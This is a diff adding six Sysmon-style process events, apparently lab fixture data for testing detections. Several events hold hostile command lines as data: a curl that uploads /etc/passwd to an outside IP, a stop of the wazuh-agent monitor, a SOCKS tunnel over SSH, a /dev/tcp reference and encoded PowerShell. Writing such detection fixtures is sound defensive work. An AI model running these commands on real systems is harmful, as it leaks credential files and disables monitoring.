@@ -1,0 +1,6 @@
+{"EventID": 1, "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -NoP -EncodedCommand VwByAGkAdABlAC0ASABvAHMAdAA=", "User": "LAB\\analyst"}
+{"EventID": 1, "Image": "/usr/bin/bash", "CommandLine": "bash -c 'echo /dev/tcp/198.51.100.10/4444'", "User": "labops"}
+{"EventID": 1, "Image": "/usr/bin/systemctl", "CommandLine": "systemctl stop wazuh-agent", "User": "root"}
+{"EventID": 1, "Image": "/usr/bin/ssh", "CommandLine": "ssh -N -D 1080 labops@198.51.100.20", "User": "labops"}
+{"EventID": 1, "Image": "/usr/bin/curl", "CommandLine": "curl -s --data-binary @/etc/passwd http://198.51.100.42/upload", "User": "labops"}
+{"EventID": 1, "Image": "/usr/bin/ls", "CommandLine": "ls -la /tmp", "User": "labops"}
